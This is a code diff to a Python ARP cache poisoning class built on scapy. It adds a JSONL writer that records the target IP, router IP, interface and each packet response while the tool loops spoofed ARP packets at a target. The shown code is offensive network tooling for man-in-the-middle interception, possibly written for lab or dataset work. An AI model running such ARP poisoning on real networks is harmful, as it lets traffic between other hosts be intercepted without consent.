@@ -1,4 +1,5 @@
 import sys
+import time
 from pathlib import Path
 from scapy.all import ARP, Ether, Dot1Q, srp, srloop, sendp, RandNum
 
@@ -9,6 +10,7 @@ sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 from variables.ether.gateway  import NetInfo
 from variables.ether.mac      import my_mac, gateway_mac, target_mac as get_mac
 from variables.utils.signals  import install_sigint_handler
+from variables.utils.dataset  import JsonlWriter
 
 from rich.console import Console
 
@@ -30,6 +32,7 @@ class ARPPoison:
         self.inactive       = False
         self.stop           = install_sigint_handler(console)
         self.stop_requested = False
+        self.writer         = JsonlWriter("arp")
 
 
     # ── ARP cache poison ──────────────────────────────────────────────────────
@@ -37,6 +40,7 @@ class ARPPoison:
     def cache_poison(self, target_ip=None):
         self.active   = True
         self.inactive = False
+        self.writer.start_run("run")
 
         try:
             # Resolve MACs/IPs once before entering the loop
@@ -67,7 +71,14 @@ class ARPPoison:
                             pdst=self.target_ip))
                     answered, _ = srloop(pkt, inter=RandNum(10, 40), count=20)
                     for _, received in answered:
-                        self.response.append(f"Response: {received.summary()}")
+                        summary = received.summary()
+                        self.response.append(f"Response: {summary}")
+                        self.writer.write({
+                            "target":   self.target_ip,
+                            "router":   self.router_ip,
+                            "iface":    selected_iface,
+                            "response": summary,
+                        })
                 except Exception as e:
                     self.response.append(f"Packet error: {e}")
                     break
